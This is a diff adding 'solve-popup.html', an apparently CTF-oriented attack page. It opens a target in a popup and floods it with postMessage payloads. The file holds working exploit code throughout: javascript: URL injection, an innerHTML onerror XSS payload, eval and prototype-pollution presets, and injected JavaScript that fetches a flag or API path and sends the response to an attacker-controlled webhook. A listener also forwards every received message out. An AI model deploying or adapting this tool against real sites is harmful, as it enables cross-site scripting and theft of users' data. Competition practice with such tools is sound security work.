@@ -1,0 +1,143 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>solve-popup</title>
+<body style="font:13px monospace;background:#111;color:#ddd;padding:8px">
+<div>solve-popup: click anywhere if the popup was blocked</div>
+<pre id="log"></pre>
+<script>
+/*
+=====================================================================
+ solve-popup.html : open the target in a popup and spam postMessage at it
+ Host it publicly (GitHub Pages / ngrok / your server), submit its URL to the bot.
+ Everything is configured with URL params, no code edits needed during the CTF.
+=====================================================================
+
+ PARAMS (all optional except t and exfil in practice)
+   t        target page to open in the popup              https://TARGET/page
+   exfil    your webhook base URL                         https://webhook.site/UUID
+   preset   built-in payload (see PRESETS below)          aura | aura-alert | jsurl | html | eval | proto
+   fp       path the injected JS fetches (flag/API)       /flag.php   (default /flag)
+   p        custom payload (JSON or plain string)         URL-ENCODE IT (encodeURIComponent)
+   str      1 = send objects as JSON.stringify(obj)       for handlers that JSON.parse(e.data)
+   seq      1 = p is an array of messages, sent in order  handshake protocols (init, data, ...)
+   n        number of send rounds                         default 40
+   ms       interval between rounds (ms)                  default 100
+   listen   1 = also log + exfil every message we receive (leak side / reply oracle)
+   ping     0 = disable debug pings to exfil              default on (ping=loaded / popup-ok / blocked / done)
+   name     window name for window.open                   default _blank
+
+ PLACEHOLDERS usable inside p (replaced in every string, also nested in JSON)
+   {{JS}}      JS that fetches fp and navigates to exfil?d=<response>
+   {{B64JS}}   base64 of {{JS}}  (use with eval(atob('{{B64JS}}')))
+   {{EXFIL}}   the exfil URL
+   {{FP}}      the fp path
+
+ EXAMPLES
+   # Aura Farm style (no origin check + location.assign(path))
+   solve-popup.html?t=https://aura-farm.ctf.ingeniums.club/products.php&preset=aura&exfil=https://WEBHOOK/&fp=/flag.php
+
+   # test only (alert) before using the bot
+   solve-popup.html?t=https://TARGET/page&preset=aura-alert
+
+   # custom schema
+   solve-popup.html?t=https://TARGET/page&exfil=https://WEBHOOK/&p=%7B%22action%22%3A%22redirect%22%2C%22url%22%3A%22javascript%3A%7B%7BJS%7D%7D%22%7D
+   #   = {"action":"redirect","url":"javascript:{{JS}}"}
+
+ NOTE: javascript: URLs are percent-decoded once, so the payload must not contain raw % or # (a warning is logged).
+=====================================================================
+*/
+
+// ---------- config (URL params override these) ----------
+const Q = new URLSearchParams(location.search);
+const CFG = {
+  target:  Q.get('t')      || 'https://TARGET/page',
+  exfil:   Q.get('exfil')  || 'https://WEBHOOK/',
+  preset:  Q.get('preset') || 'aura',
+  fp:      Q.get('fp')     || '/flag',
+  payload: Q.get('p'),                       // null when absent
+  str:     Q.get('str') === '1',
+  seq:     Q.get('seq') === '1',
+  count:   +Q.get('n')  || 40,
+  ms:      +Q.get('ms') || 100,
+  listen:  Q.get('listen') === '1',
+  ping:    Q.get('ping') !== '0',
+  name:    Q.get('name') || '_blank',
+};
+
+// ---------- helpers ----------
+const logEl = document.getElementById('log');
+const log = (...a) => { console.log(...a); logEl.textContent += a.join(' ') + '\n'; };
+const sep = CFG.exfil.includes('?') ? '&' : '?';
+const exfilSet = !CFG.exfil.includes('WEBHOOK');
+const ping = s => { if (CFG.ping && exfilSet) new Image().src = CFG.exfil + sep + 'ping=' + s + '&r=' + Math.random(); };
+const q = s => "'" + String(s).replace(/\\/g, '\\\\').replace(/'/g, "\\'") + "'";   // JS single-quoted string literal
+
+// JS injected on the target: fetch fp (same origin as the sink) and send the body to exfil
+const JS = "fetch(" + q(CFG.fp) + ").then(r=>r.text()).then(t=>location=" + q(CFG.exfil + sep + 'd=') + "+encodeURIComponent(t))";
+
+const sub = s => s.split('{{JS}}').join(JS).split('{{B64JS}}').join(btoa(JS))
+                  .split('{{EXFIL}}').join(CFG.exfil).split('{{FP}}').join(CFG.fp);
+const deep = v => typeof v === 'string' ? sub(v)
+  : Array.isArray(v) ? v.map(deep)
+  : v && typeof v === 'object' ? Object.fromEntries(Object.entries(v).map(([k, x]) => [k, deep(x)])) : v;
+
+// ---------- built-in payloads ----------
+const PRESETS = {
+  'aura':       () => ({ type: 'payment', status: 'success', path: 'javascript:' + JS }),   // Aura Farm
+  'aura-alert': () => ({ type: 'payment', status: 'success', path: 'javascript:alert(document.domain)' }),
+  'jsurl':      () => 'javascript:' + JS,                                                    // string sink -> location / href
+  'html':       () => '<img src=x onerror="' + JS + '">',                                    // innerHTML sink
+  'eval':       () => JS,                                                                    // eval / Function sink
+  'proto':      () => '{"__proto__":{"isAdmin":true}}',                                      // JSON.parse + merge
+};
+
+function build() {
+  if (CFG.payload !== null) {
+    let v; try { v = JSON.parse(CFG.payload); } catch (e) { v = CFG.payload; }
+    return deep(v);
+  }
+  const f = PRESETS[CFG.preset];
+  if (!f) { log('unknown preset: ' + CFG.preset + ' (use: ' + Object.keys(PRESETS).join(', ') + ')'); return null; }
+  return f();
+}
+
+const P = build();
+if (P === null) throw new Error('no payload');
+const list = (CFG.seq && Array.isArray(P)) ? P : [P];
+const toSend = m => (CFG.str && typeof m !== 'string') ? JSON.stringify(m) : m;
+
+const preview = JSON.stringify(list.map(toSend));
+log('payload: ' + preview);
+if (/%|#/.test(preview) && /javascript:/.test(preview)) log('WARNING: raw % or # inside a javascript: payload (it gets percent-decoded)');
+if (!exfilSet) log('WARNING: exfil not set (pings disabled). Use ?exfil=https://YOUR-WEBHOOK/');
+
+// ---------- leak side: log what the target sends back ----------
+if (CFG.listen) {
+  addEventListener('message', e => {
+    const m = typeof e.data === 'string' ? e.data : JSON.stringify(e.data);
+    log('[recv] ' + e.origin + ' ' + m);
+    if (exfilSet) new Image().src = CFG.exfil + sep + 'o=' + encodeURIComponent(e.origin) + '&m=' + encodeURIComponent(m);
+  });
+}
+
+// ---------- popup + send loop ----------
+let w = null, iv = null;
+function start() {
+  if (w && !w.closed) return;                       // already running
+  w = open(CFG.target, CFG.name);
+  if (!w) { log('popup BLOCKED: click the page'); ping('blocked'); return; }
+  log('popup opened'); ping('popup-ok');
+  let sent = 0; clearInterval(iv);
+  iv = setInterval(() => {                          // loop: the target's listener may not exist yet
+    if (w.closed) { clearInterval(iv); log('popup closed'); return; }
+    try { list.forEach(m => w.postMessage(toSend(m), '*')); sent++; }   // "*" so it is not dropped if the popup origin changes
+    catch (e) { log('send error: ' + e.message); }
+    if (sent >= CFG.count) { clearInterval(iv); log('done, rounds sent: ' + sent); ping('done'); }
+  }, CFG.ms);
+}
+
+ping('loaded');
+addEventListener('load', start);                    // bots usually allow popups on load
+addEventListener('click', start);                   // fallback for normal browsers (needs a user gesture)
+</script>
+</body>
